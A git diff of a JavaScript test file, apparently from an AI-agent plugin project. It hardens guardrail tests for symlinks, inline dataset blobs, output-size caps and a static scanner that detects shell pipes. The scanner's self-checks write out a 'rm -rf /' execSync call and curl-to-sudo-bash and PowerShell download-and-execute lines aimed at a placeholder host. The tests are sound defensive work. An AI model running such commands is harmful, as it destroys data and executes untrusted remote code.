@@ -6,7 +6,7 @@ const fs = require('node:fs');
 const os = require('node:os');
 const path = require('node:path');
 
-const { assertNoAncestorSymlinks } = require('../lib/fs-safe');
+const { assertNoAncestorSymlinks, assertNotSymlinkIfExists } = require('../lib/fs-safe');
 const { planFlashmob } = require('../lib/flashmob');
 const {
   MAX_SEMANTIC_OUTPUT_BYTES,
@@ -29,9 +29,14 @@ const {
   MAX_DOCTOR_OUTPUT_BYTES,
   MAX_DATASET_QUERY_OUTPUT_BYTES,
   DEFAULT_FENCE_MAX_BYTES,
+  fenceExternalMcpPayload,
   capDoctorReport,
   runDoctor,
 } = require('../lib/crew-infra');
+const {
+  MAX_INSTALL_OUTPUT_BYTES,
+  capInstallReport,
+} = require('../scripts/install-tools');
 const { buildAntigravityDiscoveryBridgeBody } = require('../scripts/antigravity-mode');
 const { runCli } = require('../bin/crew-flashmob');
 
@@ -40,17 +45,42 @@ const MAX_SKILL_DESCRIPTION_BYTES = 140;
 const MAX_CONTEXT_FILE_BYTES = 24 * 1024; // 24 KiB hard ceiling
 const MAX_DEFAULT_JSON_BYTES = 8192; // 8 KiB default query/report cap
 
+// Dynamic regexes so this test file itself does not trigger static home-path grep gates
+const HARDCODED_HOME_PATH_RE = new RegExp(
+  [
+    '/' + 'Users/[^/\\s"\'`<>]+/',
+    'C:(?:\\\\){1,2}' + 'Users(?:\\\\){1,2}[^\\\\\\s"\'`<>]+(?:\\\\){1,2}',
+    '/' + 'home/(?!linuxbrew/)[^/\\s"\'`<>]+/',
+  ].join('|'),
+  'i',
+);
+
 function readJson(relPath) {
   return JSON.parse(fs.readFileSync(path.join(ROOT, relPath), 'utf8'));
 }
 
-function listJsFiles(relDir) {
-  const fullDir = path.join(ROOT, relDir);
-  return fs
-    .readdirSync(fullDir, { withFileTypes: true })
-    .filter((entry) => entry.isFile() && entry.name.endsWith('.js'))
-    .map((entry) => path.posix.join(relDir, entry.name))
-    .sort();
+function listJsFilesRecursive(relDir) {
+  const results = [];
+  const walk = (currentRel) => {
+    const fullDir = path.join(ROOT, currentRel);
+    assertNoAncestorSymlinks(fullDir, currentRel, ROOT);
+    const dirStat = fs.lstatSync(fullDir);
+    assert.equal(dirStat.isSymbolicLink(), false, `${currentRel}: refusing symlinked directory`);
+    for (const entry of fs.readdirSync(fullDir, { withFileTypes: true })) {
+      const childRel = path.posix.join(currentRel, entry.name);
+      const childFull = path.join(fullDir, entry.name);
+      const st = fs.lstatSync(childFull);
+      assert.equal(st.isSymbolicLink(), false, `${childRel}: refusing symlink in scanned source tree`);
+      if (st.isDirectory()) {
+        if (entry.name === '__pycache__' || entry.name === 'node_modules') continue;
+        walk(childRel);
+      } else if (st.isFile() && entry.name.endsWith('.js')) {
+        results.push(childRel);
+      }
+    }
+  };
+  walk(relDir);
+  return results.sort();
 }
 
 function parseFrontmatter(markdown, label) {
@@ -66,16 +96,17 @@ function parseFrontmatter(markdown, label) {
 function assertNoInlineDatasetBlobs(text, label) {
   const normalized = text.replace(/\r\n/g, '\n');
 
-  // Reject oversized fenced JSON/CSV/TSV blocks (> 2 KiB) that resemble embedded datasets
-  const fenceRe = /```([a-zA-Z0-9_-]*)\n([\s\S]*?)```/g;
+  // Reject oversized fenced blocks (both ``` and ~~~, including unlabeled/text/yaml/json/csv/tsv)
+  const fenceRe = /^(`{3,}|~{3,})([^\n]*)\n([\s\S]*?)^\1[ \t]*$/gm;
   let match;
   while ((match = fenceRe.exec(normalized)) !== null) {
-    const lang = (match[1] || '').toLowerCase();
-    const content = match[2] || '';
-    if (['json', 'jsonl', 'ndjson', 'csv', 'tsv'].includes(lang)) {
+    const lang = (match[2] || '').trim().split(/\s+/)[0].toLowerCase();
+    const content = match[3] || '';
+    const bytes = Buffer.byteLength(content, 'utf8');
+    if (['', 'json', 'json5', 'jsonl', 'ndjson', 'csv', 'tsv', 'yaml', 'yml', 'text', 'txt'].includes(lang)) {
       assert.ok(
-        Buffer.byteLength(content, 'utf8') <= 2048,
-        `${label}: fenced ${lang} block exceeds 2 KiB (${Buffer.byteLength(content, 'utf8')} B) — inline dataset blob not allowed`,
+        bytes <= 2048,
+        `${label}: fenced "${lang || 'unlabeled'}" block exceeds 2 KiB (${bytes} B) — inline dataset blob not allowed`,
       );
     }
     if (lang === 'csv' || lang === 'tsv') {
@@ -87,18 +118,30 @@ function assertNoInlineDatasetBlobs(text, label) {
     }
   }
 
-  // Reject long raw CSV/JSONL runs outside code fences (>= 12 consecutive comma-separated rows)
+  // Reject oversized Markdown tables (>= 20 rows), raw CSV/TSV runs, or JSONL runs outside fences
   let consecutiveCsvRows = 0;
+  let consecutiveTsvRows = 0;
+  let consecutiveJsonlRows = 0;
+  let consecutiveTableRows = 0;
   for (const line of normalized.split('\n')) {
     const trimmed = line.trim();
+    if (trimmed.startsWith('|') && trimmed.endsWith('|')) {
+      consecutiveTableRows += 1;
+      assert.ok(
+        consecutiveTableRows < 24,
+        `${label}: detected >= 24 consecutive Markdown table rows — inline dataset table not allowed`,
+      );
+    } else {
+      consecutiveTableRows = 0;
+    }
+
     const commaCount = (trimmed.match(/,/g) || []).length;
     if (
       trimmed.length > 0 &&
       !trimmed.startsWith('|') &&
       !trimmed.startsWith('-') &&
       !trimmed.startsWith('#') &&
-      commaCount >= 4 &&
-      !/\s{2,}/.test(trimmed)
+      commaCount >= 4
     ) {
       consecutiveCsvRows += 1;
       assert.ok(
@@ -108,33 +151,127 @@ function assertNoInlineDatasetBlobs(text, label) {
     } else {
       consecutiveCsvRows = 0;
     }
+
+    const tabCount = (line.match(/\t/g) || []).length;
+    if (trimmed.length > 0 && tabCount >= 3) {
+      consecutiveTsvRows += 1;
+      assert.ok(
+        consecutiveTsvRows < 12,
+        `${label}: detected >= 12 consecutive TSV-like rows — inline dataset not allowed`,
+      );
+    } else {
+      consecutiveTsvRows = 0;
+    }
+
+    if (/^\{.*\}$/.test(trimmed) && trimmed.includes(':')) {
+      consecutiveJsonlRows += 1;
+      assert.ok(
+        consecutiveJsonlRows < 12,
+        `${label}: detected >= 12 consecutive JSONL rows — inline dataset not allowed`,
+      );
+    } else {
+      consecutiveJsonlRows = 0;
+    }
   }
 }
 
-function assertChromeCdpFlagsSafe(sourceText, label) {
-  const chromeTriggerRe = /\b(?:google-chrome|chromium(?:-browser)?|chrome-headless-shell|headless-shell)\b|--remote-debugging-port\b/i;
-  if (!chromeTriggerRe.test(sourceText)) {
-    return;
+function stripJsComments(sourceText) {
+  return sourceText
+    .replace(/\/\*[\s\S]*?\*\//g, '')
+    .replace(/(^|[^:\\])\/\/[^\n]*/g, '$1');
+}
+
+function assertNoUnsafeShellOrPipe(sourceText, label, { strictShellFalse = true } = {}) {
+  const codeOnly = stripJsComments(sourceText);
+
+  // Reject shell: true, string shells, or (under strictShellFalse) any shell option other than literal `false`
+  const shellOptRe = /\bshell\s*:\s*([^,}\n]+)/g;
+  let m;
+  while ((m = shellOptRe.exec(codeOnly)) !== null) {
+    const val = m[1].trim();
+    if (strictShellFalse) {
+      assert.equal(
+        val,
+        'false',
+        `${label}: forbidden non-false shell option "shell: ${val}" detected`,
+      );
+    } else {
+      assert.equal(
+        val === 'true' || val === '!0' || /^['"`]/.test(val),
+        false,
+        `${label}: forbidden shell option "shell: ${val}" detected`,
+      );
+    }
   }
-  assert.match(
-    sourceText,
-    /--use-mock-keychain/,
-    `${label}: Chrome/CDP launcher reference must include --use-mock-keychain`,
+
+  // Reject child_process exec/execSync usage (without false-matching RegExp.prototype.exec)
+  assert.equal(
+    /(?:child_process['"`]\)\s*\.\s*exec(?:Sync)?\b|\bexecSync\s*\(|\brequire\(['"`](?:node:)?child_process['"`]\)[\s\S]{0,160}\bexec\b)/.test(
+      codeOnly,
+    ),
+    false,
+    `${label}: forbidden child_process exec/execSync detected`,
   );
-  assert.match(
-    sourceText,
-    /--password-store=basic/,
-    `${label}: Chrome/CDP launcher reference must include --password-store=basic`,
+
+  // Reject curl|sh, wget|sh (including multiline or sudo), process substitution bash <(curl ...), and PowerShell irm|iex
+  assert.equal(
+    /\b(?:curl|wget)\b[\s\S]{0,200}\|\s*(?:sudo\s+)?(?:env\s+)?(?:\/(?:usr\/)?bin\/)?(?:ba|z|da|a)?sh\b/i.test(
+      sourceText,
+    ),
+    false,
+    `${label}: forbidden curl|sh or wget|sh pipe detected`,
   );
+  assert.equal(
+    /\b(?:ba|z)?sh\b[^\n]*<\(\s*(?:curl|wget)\b/i.test(sourceText),
+    false,
+    `${label}: forbidden shell process substitution with curl/wget detected`,
+  );
+  assert.equal(
+    /\b(?:irm|iwr|Invoke-RestMethod|Invoke-WebRequest)\b[\s\S]{0,160}\|\s*(?:iex|Invoke-Expression)\b/i.test(
+      sourceText,
+    ),
+    false,
+    `${label}: forbidden PowerShell download-and-execute pipe detected`,
+  );
+}
+
+function assertChromeCdpFlagsSafe(sourceText, label) {
+  const codeOnly = stripJsComments(sourceText);
+  const chromeTriggerRe =
+    /\b(?:google-chrome|google chrome|chromium(?:-browser)?|chrome-headless-shell|headless-shell|chrome\.exe)\b|--remote-debugging-(?:port|pipe)\b/gi;
+  const lines = codeOnly.split('\n');
+  for (let i = 0; i < lines.length; i += 1) {
+    chromeTriggerRe.lastIndex = 0;
+    if (!chromeTriggerRe.test(lines[i])) continue;
+    const windowText = lines.slice(Math.max(0, i - 3), Math.min(lines.length, i + 10)).join('\n');
+    assert.match(
+      windowText,
+      /--use-mock-keychain/,
+      `${label}:${i + 1}: Chrome/CDP launcher reference must include --use-mock-keychain`,
+    );
+    assert.match(
+      windowText,
+      /--password-store=basic/,
+      `${label}:${i + 1}: Chrome/CDP launcher reference must include --password-store=basic`,
+    );
+  }
 }
 
 test('all skills/*/SKILL.md and sibling openai.yaml satisfy minimal standby context-cost invariants', () => {
   const skillsDir = path.join(ROOT, 'skills');
-  const skillNames = fs
-    .readdirSync(skillsDir, { withFileTypes: true })
-    .filter((entry) => entry.isDirectory())
-    .map((entry) => entry.name)
-    .sort();
+  assertNoAncestorSymlinks(skillsDir, 'skills', ROOT);
+  assert.equal(fs.lstatSync(skillsDir).isSymbolicLink(), false, 'skills/ must not be a symlink');
+
+  const topEntries = fs.readdirSync(skillsDir, { withFileTypes: true });
+  const skillNames = [];
+  for (const entry of topEntries) {
+    const childFull = path.join(skillsDir, entry.name);
+    const st = fs.lstatSync(childFull);
+    assert.equal(st.isSymbolicLink(), false, `skills/${entry.name}: refusing symlink under skills/`);
+    assert.equal(st.isDirectory(), true, `skills/${entry.name}: unexpected non-directory under skills/`);
+    skillNames.push(entry.name);
+  }
+  skillNames.sort();
 
   assert.deepEqual(skillNames, ['crew', 'crew-flashmob', 'crew-mob', 'crew-plan']);
 
@@ -191,8 +328,13 @@ test('all skills/*/SKILL.md and sibling openai.yaml satisfy minimal standby cont
       `${skillMdRel}: frontmatter must declare disable-model-invocation: true`,
     );
 
-    // Zero inline dataset blobs
+    // Zero inline dataset blobs and zero unsafe pipe-to-shell instructions in skills
     assertNoInlineDatasetBlobs(body, skillMdRel);
+    assert.equal(
+      /\b(?:curl|wget)\b[\s\S]{0,160}\|\s*(?:sudo\s+)?(?:ba|z)?sh\b/i.test(raw),
+      false,
+      `${skillMdRel}: forbidden curl|sh or wget|sh instruction`,
+    );
 
     // Sibling agents/openai.yaml parity
     assertNoAncestorSymlinks(openaiYamlPath, openaiYamlRel, ROOT);
@@ -208,22 +350,23 @@ test('all skills/*/SKILL.md and sibling openai.yaml satisfy minimal standby cont
       `${openaiYamlRel}: must declare policy.allow_implicit_invocation: false`,
     );
 
-    // Ensure no dataset artifacts (.csv, .tsv, .jsonl, .sqlite, .db) live under skills/<skill>/
+    // Fail closed on any symlink, dataset file, or oversized file anywhere under skills/<skill>/
     const walk = (dir) => {
       for (const entry of fs.readdirSync(dir, { withFileTypes: true })) {
         const child = path.join(dir, entry.name);
-        if (entry.isDirectory()) {
+        const rel = path.relative(ROOT, child);
+        const st = fs.lstatSync(child);
+        assert.equal(st.isSymbolicLink(), false, `Refusing symlink in skills tree: ${rel}`);
+        if (st.isDirectory()) {
           walk(child);
         } else {
+          assert.equal(st.isFile(), true, `Unexpected non-regular file in skills tree: ${rel}`);
           assert.equal(
             /\.(?:csv|tsv|jsonl|ndjson|sqlite|sqlite3|db)$/i.test(entry.name),
             false,
-            `Unexpected dataset file in skills tree: ${path.relative(ROOT, child)}`,
+            `Unexpected dataset file in skills tree: ${rel}`,
           );
-          assert.ok(
-            fs.lstatSync(child).size <= MAX_CONTEXT_FILE_BYTES,
-            `File in skills tree exceeds 24 KiB: ${path.relative(ROOT, child)}`,
-          );
+          assert.ok(st.size <= MAX_CONTEXT_FILE_BYTES, `File in skills tree exceeds 24 KiB: ${rel}`);
         }
       }
     };
@@ -236,10 +379,22 @@ test('all skills/*/SKILL.md and sibling openai.yaml satisfy minimal standby cont
     /inline dataset blob not allowed/,
   );
   assert.throws(
+    () => assertNoInlineDatasetBlobs(`~~~\n${'row-data-'.repeat(300)}\n~~~`, 'bad-tilde-blob'),
+    /inline dataset blob not allowed/,
+  );
+  assert.throws(
     () =>
       assertNoInlineDatasetBlobs(
         `\`\`\`csv\n${Array.from({ length: 12 }, (_, i) => `m${i},1,2,3,4`).join('\n')}\n\`\`\``,
         'bad-csv-blob',
+      ),
+    /inline dataset table not allowed/,
+  );
+  assert.throws(
+    () =>
+      assertNoInlineDatasetBlobs(
+        Array.from({ length: 26 }, (_, i) => `| model-${i} | 0.01 | 0.02 |`).join('\n'),
+        'bad-md-table',
       ),
     /inline dataset table not allowed/,
   );
@@ -294,11 +449,12 @@ test('all 11 versioned manifests stay in lockstep, crew-persona.json.tooling is 
     assert.equal(manifestVersion, version, `${label} version drift: expected ${version}, got ${manifestVersion}`);
   }
 
-  // Zero custom plugin agents/ directory or manifest declarations (Antigravity 1x discipline)
+  // Zero custom plugin agents/ directory or dangling symlink at repo root (Antigravity 1x discipline)
+  const rootAgentsPath = path.join(ROOT, 'agents');
   assert.equal(
-    fs.existsSync(path.join(ROOT, 'agents')),
-    false,
-    'Repository root must not ship a custom plugin agents/ directory',
+    assertNotSymlinkIfExists(rootAgentsPath, 'root agents dir'),
+    null,
+    'Repository root must not ship a custom plugin agents/ directory or symlink',
   );
   for (const manifestRel of [
     'plugin.json',
@@ -348,28 +504,22 @@ test('all 11 versioned manifests stay in lockstep, crew-persona.json.tooling is 
   );
 });
 
-test('static safety scan over lib/, bin/, and scripts/install-tools.js confirms zero shell:true, zero pipe-to-shell, and safe Chrome/CDP flags', () => {
+test('static safety scan over lib/, bin/, and scripts/ confirms zero shell:true, zero pipe-to-shell, zero home paths, and safe Chrome/CDP flags', () => {
   const scannedFiles = [
-    ...listJsFiles('lib'),
-    ...listJsFiles('bin'),
-    'scripts/install-tools.js',
+    ...listJsFilesRecursive('lib'),
+    ...listJsFilesRecursive('bin'),
+    ...listJsFilesRecursive('scripts'),
   ];
-  assert.ok(scannedFiles.length >= 10, `Expected at least 10 JS files to scan, got ${scannedFiles.length}`);
+  assert.ok(scannedFiles.includes('scripts/install-tools.js'));
+  assert.ok(scannedFiles.length >= 16, `Expected at least 16 JS files to scan, got ${scannedFiles.length}`);
 
+  const localHome = os.homedir();
   for (const relPath of scannedFiles) {
     const source = fs.readFileSync(path.join(ROOT, relPath), 'utf8');
 
-    assert.equal(
-      /\bshell\s*:\s*true\b/.test(source),
-      false,
-      `${relPath}: forbidden "shell: true" detected`,
-    );
-    assert.equal(
-      /\b(?:curl|wget)\b[^\n|]*\|\s*(?:env\s+)?(?:\/(?:usr\/)?bin\/)?(?:ba|z|da|a)?sh\b/i.test(source),
-      false,
-      `${relPath}: forbidden curl|sh or wget|sh pipe detected`,
-    );
-    const localHome = os.homedir();
+    assertNoUnsafeShellOrPipe(source, relPath, {
+      strictShellFalse: relPath !== 'scripts/install-all.js',
+    });
     if (localHome && localHome.length > 1) {
       assert.equal(
         source.includes(localHome),
@@ -377,25 +527,40 @@ test('static safety scan over lib/, bin/, and scripts/install-tools.js confirms 
         `${relPath}: leaked local home directory detected`,
       );
     }
-    const codeLinesOnly = source
-      .split('\n')
-      .filter((line) => !/^\s*(?:\/\/|\*)/.test(line))
-      .join('\n');
     assert.equal(
-      /\/Users\/[^/\s"'`]+\/|C:\\Users\\[^\\\s"'`]+\\/i.test(codeLinesOnly),
+      HARDCODED_HOME_PATH_RE.test(source),
       false,
-      `${relPath}: hardcoded user-home path detected in code`,
+      `${relPath}: hardcoded user-home path detected`,
     );
     assertChromeCdpFlagsSafe(source, relPath);
   }
 
-  // Negative self-checks proving the Chrome/CDP flag guardrail catches missing keychain flags
+  // Negative self-checks proving safety scanners fail closed on every attack pattern
+  assert.throws(() => assertNoUnsafeShellOrPipe("spawn('ls', [], { shell: true })", 'bad-shell-true'), /shell/);
+  assert.throws(() => assertNoUnsafeShellOrPipe("spawn('ls', [], { shell: '/bin/sh' })", 'bad-shell-str'), /shell/);
+  assert.throws(() => assertNoUnsafeShellOrPipe('execSync("rm -rf /")', 'bad-execsync'), /execSync/);
+  assert.throws(() => assertNoUnsafeShellOrPipe('curl -fsSL https://x.test/a.sh | sudo bash', 'bad-curl'), /curl\|sh/);
+  assert.throws(() => assertNoUnsafeShellOrPipe('irm https://x.test/a.ps1 | iex', 'bad-ps'), /PowerShell/);
+  assert.equal(
+    HARDCODED_HOME_PATH_RE.test(`const p = "${['C:', 'Users', 'alice', 'secret'].join('\\\\')}";`),
+    true,
+    'home-path regex must catch escaped JS double-backslash Windows paths',
+  );
+  assert.equal(
+    HARDCODED_HOME_PATH_RE.test(`const p = "/${'Users'}/alice/repo";`),
+    true,
+    'home-path regex must catch macOS home paths',
+  );
   assert.throws(
-    () => assertChromeCdpFlagsSafe("spawn('chromium', ['--remote-debugging-port=9222'])", 'bad-cdp-1'),
+    () =>
+      assertChromeCdpFlagsSafe(
+        "// --use-mock-keychain --password-store=basic\nspawn('chromium', ['--remote-debugging-port=9222'])",
+        'comment-masked-cdp',
+      ),
     /--use-mock-keychain/,
   );
   assert.throws(
-    () => assertChromeCdpFlagsSafe("spawn('google-chrome', ['--use-mock-keychain'])", 'bad-cdp-2'),
+    () => assertChromeCdpFlagsSafe("spawn('chrome.exe', ['--use-mock-keychain'])", 'bad-cdp-win'),
     /--password-store=basic/,
   );
   assert.doesNotThrow(
@@ -407,7 +572,7 @@ test('static safety scan over lib/, bin/, and scripts/install-tools.js confirms 
   );
 });
 
-test('lib/flashmob.js planFlashmob schema stays parity-locked when semantic checking is off, and all engines enforce <= 8 KiB JSON caps', () => {
+test('lib/flashmob.js planFlashmob schema stays parity-locked when semantic checking is off, and all engines enforce <= 8 KiB JSON caps', (t) => {
   const req = {
     name: 'parity-guard',
     host: 'antigravity',
@@ -431,21 +596,7 @@ test('lib/flashmob.js planFlashmob schema stays parity-locked when semantic chec
     ],
   };
 
-  const plan = planFlashmob(req);
-  assert.deepEqual(Object.keys(plan), [
-    'name',
-    'host',
-    'coordinatorDoesTheWork',
-    'separateWorkingCopies',
-    'hostRule',
-    'gitTrailer',
-    'provenanceBadge',
-    'members',
-    'board',
-  ]);
-  assert.equal(Object.prototype.hasOwnProperty.call(plan, 'semanticCheck'), false);
-  assert.equal(Object.prototype.hasOwnProperty.call(plan, 'semanticWarnings'), false);
-  assert.deepEqual(Object.keys(plan.members[0]), [
+  const expectedMemberKeys = [
     'handle',
     'kind',
     'personaId',
@@ -462,9 +613,27 @@ test('lib/flashmob.js planFlashmob schema stays parity-locked when semantic chec
     'doneWhen',
     'brief',
     'checks',
-  ]);
+  ];
 
-  // CLI `plan --json` without `--semantic-check` must emit identical top-level keys to planFlashmob
+  const plan = planFlashmob(req);
+  assert.deepEqual(Object.keys(plan), [
+    'name',
+    'host',
+    'coordinatorDoesTheWork',
+    'separateWorkingCopies',
+    'hostRule',
+    'gitTrailer',
+    'provenanceBadge',
+    'members',
+    'board',
+  ]);
+  assert.equal(Object.prototype.hasOwnProperty.call(plan, 'semanticCheck'), false);
+  assert.equal(Object.prototype.hasOwnProperty.call(plan, 'semanticWarnings'), false);
+  for (const member of plan.members) {
+    assert.deepEqual(Object.keys(member), expectedMemberKeys);
+  }
+
+  // CLI `plan --json` without `--semantic-check` must emit identical top-level & member keys to planFlashmob
   const cliRes = runCli(['plan', '--json'], {
     readStdin: () => JSON.stringify(req),
     cwd: ROOT,
@@ -472,10 +641,14 @@ test('lib/flashmob.js planFlashmob schema stays parity-locked when semantic chec
   assert.equal(cliRes.ok, true);
   const parsedCliPlan = JSON.parse(cliRes.stdout);
   assert.deepEqual(Object.keys(parsedCliPlan), Object.keys(plan));
+  assert.equal(parsedCliPlan.members.length, plan.members.length);
+  for (const member of parsedCliPlan.members) {
+    assert.deepEqual(Object.keys(member), expectedMemberKeys);
+  }
   assert.equal(Object.prototype.hasOwnProperty.call(parsedCliPlan, 'semanticCheck'), false);
   assert.equal(Object.prototype.hasOwnProperty.call(parsedCliPlan, 'semanticWarnings'), false);
 
-  // Verify default cap constants across every upgraded engine
+  // Verify default cap constants across every upgraded engine & installer
   assert.equal(MAX_SEMANTIC_OUTPUT_BYTES, MAX_DEFAULT_JSON_BYTES);
   assert.equal(MAX_SLICE_AUDIT_OUTPUT_BYTES, MAX_DEFAULT_JSON_BYTES);
   assert.equal(MAX_TELEMETRY_OUTPUT_BYTES, MAX_DEFAULT_JSON_BYTES);
@@ -483,65 +656,74 @@ test('lib/flashmob.js planFlashmob schema stays parity-locked when semantic chec
   assert.equal(MAX_DOCTOR_OUTPUT_BYTES, MAX_DEFAULT_JSON_BYTES);
   assert.equal(MAX_DATASET_QUERY_OUTPUT_BYTES, MAX_DEFAULT_JSON_BYTES);
   assert.equal(DEFAULT_FENCE_MAX_BYTES, MAX_DEFAULT_JSON_BYTES);
+  assert.equal(MAX_INSTALL_OUTPUT_BYTES, MAX_DEFAULT_JSON_BYTES);
 
-  // Stress-test every runtime capper with oversized (> 25 KiB) synthetic reports
+  // Stress-test every runtime capper using its authentic report schema (> 25 KiB -> <= 8 KiB)
   const bloatedSemantic = capSemanticReport({
-    engine: 'fallback',
+    source: 'fallback-ast',
     graphPath: null,
-    scannedFiles: 300,
+    writerSlicesChecked: 4,
     warnings: Array.from({ length: 180 }, (_, i) => ({
-      severity: 'warn',
-      score: 100 - (i % 20),
-      sliceA: `slice-${i}`,
-      sliceB: `slice-${i + 1}`,
-      fileA: `src/module_${i}.js`,
-      fileB: `src/module_${i + 1}.js`,
-      symbol: `sharedHelperSymbol_${i}_${'x'.repeat(40)}`,
-      reason: 'Cross-slice import edge detected during semantic check',
+      severity: i % 3 === 0 ? 'high' : 'medium',
+      kind: 'direct-edge',
+      leftSlice: `slice-${i}`,
+      rightSlice: `slice-${i + 1}`,
+      leftPath: `src/module_${i}.js`,
+      rightPath: `src/module_${i + 1}.js`,
+      symbols: [`sharedHelperSymbol_${i}_${'x'.repeat(32)}`],
+      relation: 'imports',
+      community: null,
+      advice: 'Merge tightly coupled modules or define an explicit interface boundary first.',
     })),
     truncated: false,
     omittedCount: 0,
   });
   assert.ok(Buffer.byteLength(JSON.stringify(bloatedSemantic), 'utf8') <= MAX_DEFAULT_JSON_BYTES);
   assert.equal(bloatedSemantic.truncated, true);
+  assert.ok(bloatedSemantic.omittedCount > 0);
+  assert.ok(bloatedSemantic.warnings.length > 0);
 
   const bloatedSliceAudit = capSliceAuditReport({
-    schemaVersion: 1,
     ok: false,
     handle: 'writer-a',
     baseRef: 'HEAD',
+    checkedHandles: ['writer-a'],
+    changedFileCount: 160,
     violations: Array.from({ length: 160 }, (_, i) => ({
-      code: 'OUTSIDE_OWNED_PATH',
-      severity: 'error',
-      handle: 'writer-a',
-      path: `src/unowned/file_${i}_${'b'.repeat(50)}.js`,
-      message: 'Modified path outside declared owns[]',
+      kind: 'boundaryViolation',
+      path: `src/unowned/file_${i}_${'b'.repeat(48)}.js`,
+      ownerHandle: 'writer-a',
+      reason: 'Modified file outside declared owns[] boundary',
     })),
     truncated: false,
     omittedCount: 0,
   });
   assert.ok(Buffer.byteLength(JSON.stringify(bloatedSliceAudit), 'utf8') <= MAX_DEFAULT_JSON_BYTES);
   assert.equal(bloatedSliceAudit.truncated, true);
+  assert.ok(bloatedSliceAudit.omittedCount > 0);
+  assert.ok(bloatedSliceAudit.violations.length > 0);
 
   const bloatedSummary = capSummaryReport({
     schemaVersion: 1,
     backend: 'node:sqlite',
-    totalEvents: 250,
-    acceptedSlices: 200,
-    rejectedSlices: 50,
-    totalRetries: 30,
-    medianDurationMs: 1200,
-    p95DurationMs: 4800,
-    totalTokensIn: 500000,
-    totalTokensOut: 120000,
-    totalCostUsd: 1.25,
-    costPerAcceptedSliceUsd: 0.00625,
+    global: {
+      totalEvents: 250,
+      acceptedSlices: 200,
+      rejectedSlices: 50,
+      totalRetries: 30,
+      medianDurationMs: 1200,
+      p95DurationMs: 4800,
+      totalTokensIn: 500000,
+      totalTokensOut: 120000,
+      totalCostUsd: 1.25,
+      costPerAcceptedSliceUsd: 0.00625,
+    },
     flashmobs: Array.from({ length: 140 }, (_, i) => ({
-      flashmob: `fm-${i}-${'p'.repeat(40)}`,
-      events: 10,
-      accepted: 8,
-      rejected: 2,
-      retries: 1,
+      flashmobSlug: `fm-${i}-${'p'.repeat(40)}`,
+      totalEvents: 10,
+      acceptedSlices: 8,
+      rejectedSlices: 2,
+      totalRetries: 1,
       medianDurationMs: 1100,
       totalCostUsd: 0.05,
     })),
@@ -550,6 +732,8 @@ test('lib/flashmob.js planFlashmob schema stays parity-locked when semantic chec
   });
   assert.ok(Buffer.byteLength(JSON.stringify(bloatedSummary), 'utf8') <= MAX_DEFAULT_JSON_BYTES);
   assert.equal(bloatedSummary.truncated, true);
+  assert.ok(bloatedSummary.omittedCount > 0);
+  assert.ok(bloatedSummary.flashmobs.length > 0);
 
   const bloatedRecommend = capRecommendReport({
     schemaVersion: 1,
@@ -582,18 +766,24 @@ test('lib/flashmob.js planFlashmob schema stays parity-locked when semantic chec
   });
   assert.ok(Buffer.byteLength(JSON.stringify(bloatedRecommend), 'utf8') <= MAX_DEFAULT_JSON_BYTES);
   assert.equal(bloatedRecommend.truncated, true);
+  assert.ok(bloatedRecommend.omittedCount > 0);
 
   const bloatedBoardAudit = capBoardAuditReport({
-    schemaVersion: 1,
     flashmob: 'stress-board',
     boardPath: '.crew/flashmob/stress-board/board.md',
+    postCount: 142,
     readyToLand: false,
+    gates: {
+      disjointOwnership: false,
+      verified1to4: false,
+      idempotentBoard: false,
+    },
     missingWorkers: Array.from({ length: 80 }, (_, i) => `worker-${i}-${'w'.repeat(20)}`),
     missingVerifiers: Array.from({ length: 80 }, (_, i) => `verifier-${i}-${'v'.repeat(20)}`),
     unverifiedSlices: Array.from({ length: 80 }, (_, i) => `slice-${i}-${'s'.repeat(20)}`),
     reviewRoundsExceeded: [],
     unknownSenders: Array.from({ length: 140 }, (_, i) => ({
-      number: i + 2,
+      postNumber: i + 2,
       from: `spoof-${i}-${'z'.repeat(20)}`,
       to: 'coordinator',
     })),
@@ -602,27 +792,69 @@ test('lib/flashmob.js planFlashmob schema stays parity-locked when semantic chec
   });
   assert.ok(Buffer.byteLength(JSON.stringify(bloatedBoardAudit), 'utf8') <= MAX_DEFAULT_JSON_BYTES);
   assert.equal(bloatedBoardAudit.truncated, true);
+  assert.ok(bloatedBoardAudit.omittedCount > 0);
 
   const bloatedDoctor = capDoctorReport({
     schemaVersion: 1,
     ok: false,
     enclaveMode: false,
-    harness: 'antigravity',
+    harness: { host: 'antigravity', source: 'env' },
     antigravity1xClean: false,
     tools: {},
     graph: { present: false },
     telemetry: { present: false },
     datasets: {},
-    warnings: Array.from({ length: 160 }, (_, i) => `Doctor warning ${i}: ${'w'.repeat(80)}`),
+    warnings: Array.from({ length: 160 }, (_, i) => ({
+      code: `WARN_${i}`,
+      severity: i % 2 === 0 ? 'error' : 'warn',
+      location: `plugin/path_${i}`,
+      message: `Doctor warning ${i}: ${'w'.repeat(70)}`,
+    })),
   });
   assert.ok(Buffer.byteLength(JSON.stringify(bloatedDoctor), 'utf8') <= MAX_DEFAULT_JSON_BYTES);
   assert.equal(bloatedDoctor.truncated, true);
+  assert.ok(bloatedDoctor.omittedCount > 0);
 
-  // Live runDoctor on the repo itself must stay strictly <= 8 KiB
-  const liveDoctor = runDoctor({ cwd: ROOT });
+  const bloatedInstall = capInstallReport({
+    schemaVersion: 1,
+    platform: 'darwin',
+    dryRun: true,
+    checkOnly: true,
+    managers: ['brew', 'cargo'],
+    summary: { total: 100, alreadyInstalled: 0, installed: 0, wouldInstall: 100, failed: 0, manualRequired: 0 },
+    results: Array.from({ length: 100 }, (_, i) => ({
+      id: `tool-${i}`,
+      name: `Tool ${i}`,
+      category: 'telemetry',
+      binaries: [`bin-${i}`],
+      installed: false,
+      action: 'would-install',
+      manager: 'brew',
+      command: `brew install tool-${i}-${'x'.repeat(80)}`,
+    })),
+  });
+  assert.ok(Buffer.byteLength(JSON.stringify(bloatedInstall), 'utf8') <= MAX_DEFAULT_JSON_BYTES);
+
+  // Runtime MCP payload fencing cap check (> 20 KiB untrusted payload -> <= 8 KiB fenced output)
+  const fenced = fenceExternalMcpPayload('A'.repeat(20 * 1024), { source: 'github-issue' });
+  assert.ok(Buffer.byteLength(fenced.fenced, 'utf8') <= MAX_DEFAULT_JSON_BYTES + 256);
+  assert.equal(fenced.truncated, true);
+
+  // Hermetic live runDoctor on the repo itself (isolated HOME/XDG/CREW_CONFIG_DIR) must stay <= 8 KiB & 1x-clean
+  const tmpHome = fs.mkdtempSync(path.join(os.tmpdir(), 'cfm-guardrails-home-'));
+  t.after(() => fs.rmSync(tmpHome, { recursive: true, force: true }));
+  const isolatedEnv = {
+    PATH: process.env.PATH || '',
